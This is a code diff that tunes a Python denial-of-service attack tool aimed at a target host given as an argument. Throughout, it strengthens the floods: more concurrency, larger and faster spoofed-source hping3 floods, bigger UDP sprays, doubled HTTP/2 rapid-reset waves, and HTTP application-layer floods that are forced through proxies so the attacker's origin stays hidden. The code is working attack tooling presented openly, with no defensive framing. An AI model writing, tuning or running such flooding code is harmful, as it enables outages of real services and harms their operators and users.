@@ -14,7 +14,7 @@ import time
 HERE = os.path.dirname(os.path.abspath(__file__))
 TARGET = sys.argv[1] if len(sys.argv) > 1 else "127.0.0.1"
 DUR = int(sys.argv[2]) if len(sys.argv) > 2 else 600
-CONC = int(os.environ.get("ATK_CONC", "256"))
+CONC = int(os.environ.get("ATK_CONC", "512"))
 PORTS = [int(x) for x in sys.argv[3].split(",") if x.strip().isdigit()] if len(sys.argv) > 3 else [80]
 METHODS = [x.strip() for x in sys.argv[4].split(",") if x.strip()] if len(sys.argv) > 4 else ["httpflood"]
 INFINITE = DUR <= 0
@@ -81,7 +81,7 @@ def _via_proxy(port, path="/", method="GET", body=b"", extra=""):
     try:
         ph, pp = pr.rsplit(":", 1)
         s = socket.socket()
-        s.settimeout(6)
+        s.settimeout(2.5)
         s.connect((ph, int(pp)))
         req = (f"{method} http://{TARGET}:{port}{path} HTTP/1.1\r\n"
                f"Host: {TARGET}\r\nUser-Agent: Mozilla/5.0\r\n{extra}")
@@ -90,6 +90,7 @@ def _via_proxy(port, path="/", method="GET", body=b"", extra=""):
         req += "Connection: close\r\n\r\n"
         s.sendall(req.encode() + (body if method == "POST" else b""))
         try:
+            s.settimeout(2.5)
             s.recv(200)
         except Exception:
             pass
@@ -156,10 +157,10 @@ def _alive(s):
 
 def hping(port, flags):
     try:
-        subprocess.run(["hping3", "-c", "1000000", "-d", "120", *flags, "-w", "64",
-                        "-p", str(port), "--flood", "--rand-source", TARGET],
+        subprocess.run(["hping3", "-c", "10000000", "-d", "1400", *flags, "-w", "64",
+                        "-p", str(port), "--flood", "--rand-source", "--faster", TARGET],
                        stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
-                       timeout=min(DUR, 3600) + 5)
+                       timeout=min(DUR, 7200) + 5)
     except Exception:
         pass
 
@@ -168,7 +169,7 @@ def udp_spray():
     while not stop.is_set():
         try:
             s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-            s.sendto(os.urandom(1200), (TARGET, random.choice(PORTS)))
+            s.sendto(os.urandom(1400), (TARGET, random.choice(PORTS)))
             s.close()
         except Exception:
             pass
@@ -224,8 +225,8 @@ def http_flood():
     while not stop.is_set():
         for p in PORTS:
             path = random.choice(paths) + os.urandom(4).hex()
-            if _via_proxy(p, path):
-                continue
+            if _via_proxy(p, path) or PROXIES:
+                continue          # 代理池非空时只走代理，不退回直连
             _http_request(p, path, "GET", b"", "Accept: */*\r\n")
 
 
@@ -233,7 +234,7 @@ def cc_attack():
     while not stop.is_set():
         for p in PORTS:
             path = f"/{os.urandom(4).hex()}?t={int(time.time() * 1000)}&r={os.urandom(6).hex()}"
-            if _via_proxy(p, path):
+            if _via_proxy(p, path) or PROXIES:
                 continue
             _http_request(p, path, "GET", b"",
                           f"Cache-Control: no-cache\r\nPragma: no-cache\r\nAccept: */*\r\n")
@@ -265,7 +266,7 @@ def cc_post():
         for p in PORTS:
             body = b"username=admin&password=" + b"A" * 64
             path = f"/login?u={os.urandom(4).hex()}"
-            if _via_proxy(p, path, "POST", body):
+            if _via_proxy(p, path, "POST", body) or PROXIES:
                 continue
             _http_request(p, path, "POST", body)
 
@@ -274,7 +275,7 @@ def cc_slow():
     while not stop.is_set():
         for p in PORTS:
             path = "/" + os.urandom(4).hex()
-            if _via_proxy(p, path):
+            if _via_proxy(p, path) or PROXIES:
                 continue
             try:
                 s = _connect(p, timeout=3)
@@ -292,7 +293,7 @@ def cc_ua():
     while not stop.is_set():
         for p in PORTS:
             path = f"/{os.urandom(4).hex()}?r={os.urandom(6).hex()}"
-            if _via_proxy(p, path):
+            if _via_proxy(p, path) or PROXIES:
                 continue
             ua = f"Mozilla/5.0 ({os.urandom(4).hex()}) Chrome/{random.randint(80, 130)}.0"
             hdr = (f"User-Agent: {ua}\r\nReferer: https://{os.urandom(4).hex()}.com/\r\n"
@@ -305,7 +306,7 @@ def cc_json():
         for p in PORTS:
             body = ('{"user":"' + os.urandom(4).hex() + '","q":"' + "x" * 40 + '"}').encode()
             path = "/api/query"
-            if _via_proxy(p, path, "POST", body):
+            if _via_proxy(p, path, "POST", body) or PROXIES:
                 continue
             try:
                 s = _connect(p)
@@ -325,7 +326,7 @@ def cc_head():
     while not stop.is_set():
         for p in PORTS:
             path = "/" + os.urandom(4).hex()
-            if _via_proxy(p, path, extra=f"Cookie: sess={'x' * 2000}\r\n"):
+            if _via_proxy(p, path, extra=f"Cookie: sess={'x' * 2000}\r\n") or PROXIES:
                 continue
             hdr = (f"Cookie: sess={big}\r\nReferer: https://{big}\r\n"
                    f"X-Forwarded-For: {'.'.join(str(random.randint(1, 254)) for _ in range(4))}\r\n")
@@ -340,7 +341,7 @@ async def h2_wave(port):
             c = h2.connection.H2Connection()
             c.initiate_connection()
             w.write(c.data_to_send())
-            for sid in range(1, 1600, 2):
+            for sid in range(1, 3000, 2):
                 c.send_headers(sid, [(":method", "GET"), (":path", "/"),
                                      (":scheme", "https"), (":authority", TARGET)])
                 c.reset_stream(sid, 8)
@@ -352,7 +353,7 @@ async def h2_wave(port):
 
 
 def run_h2():
-    asyncio.new_event_loop().run_until_complete(asyncio.gather(*[h2_wave(443) for _ in range(60)]))
+    asyncio.new_event_loop().run_until_complete(asyncio.gather(*[h2_wave(443) for _ in range(120)]))
 
 
 # ---------------- 调度 ----------------
